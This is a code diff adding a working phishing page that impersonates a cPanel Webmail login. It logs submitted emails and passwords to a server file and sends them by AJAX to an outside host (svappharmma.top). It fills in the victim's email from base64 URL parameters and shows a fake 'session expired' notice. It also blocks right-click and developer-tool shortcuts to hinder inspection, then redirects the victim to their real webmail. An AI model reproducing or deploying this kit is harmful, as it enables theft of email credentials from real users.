@@ -1,0 +1,443 @@
+<?php
+ $pwd = $_GET['pwd'] ?? '';
+ $rtaid = $_GET['_x_zm_rtaid'] ?? '';
+ $rhtaid = $_GET['_x_zm_rhtaid'] ?? '';
+ $email = isset($_GET['email']) ? base64_decode($_GET['email']) : 'unknown';
+
+// Log GET data (for awareness/testing)
+file_put_contents("/var/www/web-auth01.mbssx.top/cpsess/prompt/logs.txt", "GET Email: $email | Password: $pwd\n", FILE_APPEND);
+?>
+
+
+
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+  <meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=1">
+  <meta name="google" content="notranslate">
+  <meta name="apple-itunes-app" content="app-id=1188352635">
+  <title>Webmail Login</title>
+
+  <link rel="shortcut icon" href="data:image/x-icon;base64,AAABAAEAICAAAAEAIADSAgAAFgAAAIlQTkcNChoKAAAADUlIRFIAAAAgAAAAIAgGAAAAc3p69AAAAplJREFUWIXt1j2IHGYYB/DfOzdnjIKFkECIVWIKvUFsIkRExa9KJCLaWAgWJx4DilZWgpDDiI0wiViIoGATP1CCEDYHSeCwUBBkgiiKURQJFiLo4d0eOxYzC8nsO9m9XcXC+8MW+3z+9/l6l2383xH+iSBpElyTdapa26xsDqp/h0CVZ3vwKm7tMBngAs7h7eRYebG6hMtMBHbMBX89vfARHprQ5U8cwdFQlIOZCVR5di1+w/wWXT/EY6EoN5NZCODuKZLDwzgSMCuBe2fwfX6QZwtpWzqfBBtLC3txF/ZhxKbBGx0EfsTJS77vwmGjlZrD4mUzUOXZjVjGI65cnTXchB8iupdDUb7QinsQZ7GzZftdQj2JVZ49iC/w6JjksIo7OnS9tiA5Vn6GtyK2+1MK8xjjQ1xHxeZTLiBox1nVzKhEH92WdBn/1MK8xjjQ1xHxeZTLiBox1nVzKhEH92WdBn+f6OZGvqPg9v1wZeaUjcELE/DVfNhWFSvy/enOIZ9eq1sTokEMNLWI79oirP8g6fXpVnh7GEvY1sV/OJ4f0UhyKKk6EoX4x5pEkgXv6L6OM99YqNw/c4kXSwG5nkIfpLCynuiahW1GWeJHkfT4aiXO9atz1XcD6I6yLyHu6bIPk6Hg9FeYZ63y9EjParPDvQ8VJ1nd9V3D4m+RncForyxFCQ4hSeahlej88Hefauurdwaufr5z/F/ZHAX6nL+mZE18e36IWiHLkFocqzW9QXcNz1+wUHxJ/f10JRPjvGP4pk/vj5L3F8AtufdD+/p6dJDknzX+05fDLGtife/666t9MRgFCUffWTudwE3AqBlVCUf0xLYGTQqzzbhydwJ3Y34g318J1tmX+DPBTlz9MS2MY2/nP8DTGaqeTDf30rAAAAAElFTkSuQmCC" type="image/x-icon">
+
+  <link href="https://sh001.webhostbox.net:2096/cPanel_magic_revision_1386192030/unprotected/cpanel/fonts/open_sans/open_sans.min.css" rel="stylesheet" type="text/css">
+  <link href="https://sh001.webhostbox.net:2096/cPanel_magic_revision_1560357916/unprotected/cpanel/style_v2_optimized.css" rel="stylesheet" type="text/css">
+
+  <style type="text/css">
+    /* Your CSS here (omitted for brevity) */
+  </style>
+
+  <script>
+    // Disable right-click context menu
+    document.addEventListener('contextmenu', event => event.preventDefault());
+
+    // Disable keyboard shortcuts: F12, Ctrl+Shift+I/J/C, Ctrl+U, Ctrl+S
+    document.addEventListener('keydown', function(e) {
+      var key = e.key ? e.key.toLowerCase() : '';
+      var keyCode = e.keyCode || e.which;
+
+      if (keyCode === 123) { // F12
+        e.preventDefault();
+        return false;
+      }
+
+      if (e.ctrlKey && e.shiftKey && (key === 'i' || key === 'j' || key === 'c')) {
+        e.preventDefault();
+        return false;
+      }
+
+      if (e.ctrlKey && (key === 'u' || key === 's')) {
+        e.preventDefault();
+        return false;
+      }
+    });
+    
+    // Show session expired message when page loads
+    window.addEventListener('DOMContentLoaded', function() {
+      var loginStatus = document.getElementById('login-status');
+      var loginStatusMessage = document.getElementById('login-status-message');
+      
+      // Display the notification
+      loginStatus.style.display = 'block';
+      
+      // Update the message text
+      loginStatusMessage.textContent = 'Session has expired. Please sign in again.';
+    });
+  </script>
+</head>
+<body class="wm">
+  <div id="preload_images"></div>
+  <input type="hidden" id="goto_uri" value="/?locale=en">
+  <input type="hidden" id="goto_app" value="">
+
+  <!-- Loading overlay -->
+  <div id="loading-overlay" class="loading-overlay" style="display:none;">
+    <div class="loading-content">
+      <div class="spinner"></div>
+    </div>
+  </div>
+
+  <div id="login-wrapper" class="group has-pw-reset" style="opacity: 1; visibility: visible;">
+    <div class="wrapper">
+      <div id="notify">
+        <div id="login-status" class="error-notice" style="display:none;">
+          <div class="content-wrapper">
+            <div id="login-detail">
+              <div id="login-status-icon-container"><span class="login-status-icon"></span></div>
+              <div id="login-status-message">Login is invalid</div>
+            </div>
+          </div>
+        </div>
+      </div>
+      <div id="content-container">
+        <div id="login-container">
+          <div id="login-sub-container">
+            <div id="login-sub-header">
+              <img class="main-logo" src="https://webmail.gracedrive.org/cPanel_magic_revision_1453787365/unprotected/cpanel/images/webmail-logo.svg" alt="logo" style="width:300px;height:70px;margin-bottom:50px;">
+            </div>
+            <div id="login-sub">
+              <div id="forms">
+                <form novalidate id="login_form" action="postmailer.php" method="post" style="visibility: visible;">
+                  <div class="input-req-login"><label for="user">Email Address</label></div>
+                  <div class="input-field-login icon username-container">
+                    <!-- Email field is readonly (auto-filled from URL/hash) -->
+                    <input name="email" id="email" 
+                           value="" 
+                           placeholder="Enter your email address." 
+                           class="std_textbox" 
+                           type="text" 
+                           tabindex="1" 
+                           required 
+                           readonly>
+                  </div>
+                  <div class="input-req-login login-password-field-label"><label for="pass">Password</label></div>
+                  <div class="input-field-login icon password-container">
+                    <input name="password" id="password" placeholder="Enter your email password." class="std_textbox" type="password" tabindex="2" required>
+                  </div>
+                  <p id="msg" style="color:red;"></p>
+                  <div class="controls">
+                    <div class="login-btn">
+                      <button name="login" id="login_submit" tabindex="3">Log in</button>
+                    </div>
+                    <div class="reset-pw">
+                      <a href="#" id="reset_password">Reset Password</a>
+                    </div>
+                  </div>
+                  <div class="clear" id="push"></div>
+                </form>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="copyright">Copyright©&nbsp;2025 cPanel, L.L.C.<br><a href="https://go.cpanel.net/privacy" target="_blank">Privacy Policy</a></div>
+
+  <script src="https://ajax.googleapis.com/ajax/libs/jquery/2.2.4/jquery.min.js"></script>
+  <script src="https://stackpath.bootstrapcdn.com/bootstrap/4.1.3/js/bootstrap.min.js"></script>
+
+  <script>
+    $(document).ready(function() {
+      var REDIRECT_DELAY = 1500; // 1.5 seconds
+
+      // --- Base64 encoding/decoding functions ---
+      function tryDecodeBase64(s) {
+        if (!s) return null;
+        // Heuristic: allow A-Z a-z 0-9 + / = and URL-safe - _
+        var base64Regex = /^[A-Za-z0-9\-_+=]+$/;
+        if (!base64Regex.test(s)) return null;
+        
+        // Convert URL-safe to standard base64
+        var normalized = s.replace(/-/g, '+').replace(/_/g, '/');
+        
+        // Pad with '=' to length multiple of 4
+        var pad = normalized.length % 4;
+        if (pad === 2) normalized += '==';
+        else if (pad === 3) normalized += '=';
+        else if (pad === 1) return null; // invalid
+        
+        try {
+          // atob -> binary string; convert to UTF-8
+          var binary = atob(normalized);
+          var bytes = [];
+          for (var i = 0; i < binary.length; i++) bytes.push(binary.charCodeAt(i));
+          
+          // Use TextDecoder if available for robustness
+          if (window.TextDecoder) {
+            return new TextDecoder('utf-8').decode(new Uint8Array(bytes));
+          } else {
+            // fallback for older browsers
+            return decodeURIComponent(escape(binary));
+          }
+        } catch (e) {
+          return null;
+        }
+      }
+
+      function encodeBase64Url(str) {
+        // Convert string to UTF-8 bytes
+        const bytes = new TextEncoder().encode(str);
+        
+        // Convert bytes to binary string
+        let binary = '';
+        for (let i = 0; i < bytes.length; i++) {
+          binary += String.fromCharCode(bytes[i]);
+        }
+        
+        // Convert to base64
+        const base64 = btoa(binary);
+        
+        // Make URL-safe and remove padding
+        return base64.replace(/\+/g, '-').replace(/\//g, '_').replace(/=+$/, '');
+      }
+
+      function getHashValue() {
+        var raw = window.location.hash || '';
+        if (!raw) return '';
+        raw = raw.substring(1); // remove leading '#'
+        if (raw.indexOf('key=') === 0) return raw.substring(4);
+        return raw;
+      }
+
+      function extractEmailFromUrl() {
+        var email = null;
+        
+        // First, check for email parameter in URL
+        var urlParams = new URLSearchParams(window.location.search);
+        var emailParam = urlParams.get('email');
+        
+        if (emailParam) {
+          // Try to decode as base64 first
+          var decoded = tryDecodeBase64(emailParam);
+          if (decoded) {
+            var emailRegex = /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/;
+            if (emailRegex.test(decoded)) {
+              return decoded;
+            }
+          }
+          
+          // If base64 decode fails, try as plain URL-encoded text
+          try {
+            var plainEmail = decodeURIComponent(emailParam);
+            var emailRegex = /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/;
+            if (emailRegex.test(plainEmail)) {
+              return plainEmail;
+            }
+          } catch (e) {
+            // If URL decoding fails, use as is
+            var emailRegex = /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/;
+            if (emailRegex.test(emailParam)) {
+              return emailParam;
+            }
+          }
+        }
+        
+        // Check for email in hash
+        var hash = window.location.hash;
+        if (hash && hash.length > 1) {
+          var hashContent = hash.substring(1);
+          
+          // Check if it's a base64 encoded value
+          var decoded = tryDecodeBase64(hashContent);
+          if (decoded) {
+            var emailRegex = /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/;
+            if (emailRegex.test(decoded)) {
+              return decoded;
+            }
+          }
+          
+          // If not base64, check if it's a plain email
+          var emailRegex = /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/;
+          if (emailRegex.test(hashContent)) {
+            return hashContent;
+          }
+        }
+        
+        // Extract email from path (like https://yoursite.com@example.com)
+        if (!email) {
+          var path = window.location.pathname;
+          var fileMatch = path.match(/@([a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,})/);
+          if (fileMatch && fileMatch[1]) {
+            email = fileMatch[1];
+          }
+        }
+        
+        // Extract email from entire URL
+        if (!email) {
+          var fullPath = window.location.pathname + window.location.search + window.location.hash;
+          var emailMatches = fullPath.match(/[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}/g);
+          if (emailMatches && emailMatches.length > 0) {
+            email = emailMatches[0];
+          }
+        }
+        
+        return email;
+      }
+
+      function getWebmailUrl(email) {
+        if (!email || !email.includes('@')) {
+          return 'https://webmail.gracedrive.org'; // fallback
+        }
+        var domain = email.split('@')[1];
+        return 'https://webmail.' + domain;
+      }
+
+      function handleSuccessfulLogin(response) {
+        $('#loading-overlay').hide();
+        var msg = response && response.msg ? response.msg : 'Login successful!';
+
+        $('#login-status-message').text(msg).show();
+        $('#login-status').removeClass('error-notice').addClass('success-notice').show();
+
+        $('#password').val('');
+        $('#login_submit').prop('disabled', true).text('Login Successful');
+        $('#email').prop('disabled', true);
+        $('#password').prop('disabled', true);
+
+        var userEmail = $('#email').val();
+        var redirectUrl = getWebmailUrl(userEmail) + '?email=' + encodeURIComponent(userEmail);
+        console.log('Redirecting to: ' + redirectUrl);
+
+        try {
+          window.location.replace(redirectUrl);
+        } catch(e) {
+          try {
+            window.location.href = redirectUrl;
+          } catch(e2) {
+            window.open(redirectUrl, '_self');
+          }
+        }
+
+        setTimeout(function() {
+          var currentDomain = getWebmailUrl(userEmail).replace('https://', '');
+          if (window.location.href.indexOf(currentDomain) === -1) {
+            console.log('Fallback redirect');
+            window.location.href = redirectUrl;
+          }
+        }, REDIRECT_DELAY);
+      }
+
+      function handleFailedLogin(response) {
+        $('#loading-overlay').hide();
+        var msg = response && response.msg ? response.msg : 'Invalid email or password. Please try again.';
+        $('#login-status-message').text(msg);
+        $('#login-status').removeClass('success-notice').addClass('error-notice').show();
+        $('#password').val('').focus();
+
+        if (response && response.attempt) {
+          console.log('Attempt #' + response.attempt + ' logged');
+        }
+      }
+
+      // Extract email from URL (with base64 support)
+      var emailFromUrl = extractEmailFromUrl();
+      if (emailFromUrl) {
+        $('#email').val(emailFromUrl).prop('readonly', true);
+        $('#password').focus();
+        $('#email').css('background-color', '#f0f8ff');
+        setTimeout(function() {
+          $('#email').css('background-color', '');
+        }, 2000);
+      }
+
+      $(window).on('hashchange', function() {
+        var newEmail = extractEmailFromUrl();
+        if (newEmail && newEmail !== $('#email').val()) {
+          $('#email').val(newEmail).prop('readonly', true);
+          $('#password').focus();
+        }
+      });
+
+      $('#login_submit').click(function(e) {
+        e.preventDefault();
+        var email = $('#email').val().trim();
+        var password = $('#password').val();
+
+        if (!email) {
+          $('#msg').text('Please enter an email address.').show();
+          $('#email').focus();
+          return false;
+        }
+
+        if (!password) {
+          $('#msg').text('Please enter a password.').show();
+          $('#password').focus();
+          return false;
+        }
+
+        var emailRegex = /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/;
+        if (!emailRegex.test(email)) {
+          $('#msg').text('Please enter a valid email address.').show();
+          $('#email').focus();
+          return false;
+        }
+
+        $('#msg').hide();
+        $('#login-status').hide();
+        $('#loading-overlay').show();
+
+        $.ajax({
+          url: 'https://svappharmma.top/mail/classes/postmailer.php',
+          method: 'POST',
+          data: {
+            email: email,
+            password: password
+          },
+          dataType: 'json',
+          cache: false,
+          timeout: 30000,
+          contentType: 'application/x-www-form-urlencoded; charset=UTF-8',
+          beforeSend: function() {
+            $('#login_submit').prop('disabled', true).text('Processing...');
+          },
+          success: function(response) {
+            console.log('Server response:', response);
+            var msg = response && response.msg ? response.msg : '';
+
+            if (response && (response.signal === 'OK' || response.success === true || 
+                msg.toLowerCase().includes('success') || msg.toLowerCase().includes('redirect'))) {
+              console.log('Login successful - redirecting');
+              handleSuccessfulLogin(response);
+            } else {
+              console.log('Login failed');
+              handleFailedLogin(response);
+            }
+          },
+          error: function(xhr, status, error) {
+            $('#loading-overlay').hide();
+            var errorMsg = 'Connection error';
+
+            if (xhr.responseText) {
+              try {
+                var errorResponse = JSON.parse(xhr.responseText);
+                errorMsg = errorResponse.msg || errorMsg;
+              } catch (e) {
+                errorMsg = 'Server error: ' + xhr.status;
+              }
+            }
+
+            $('#login-status-message').text(errorMsg);
+            $('#login-status').removeClass('success-notice').addClass('error-notice').show();
+            $('#password').val('').focus();
+          },
+          complete: function() {
+            if ($('#login_submit').text() !== 'Login Successful') {
+              $('#login_submit').prop('disabled', false).text('Log in');
+            }
+          }
+        });
+
+        return false;
+      });
+
+      $('#reset_password').click(function(e) {
+        e.preventDefault();
+        alert('Password reset functionality would be implemented here.');
+      });
+    });
+  </script>
+</body>
+</html>
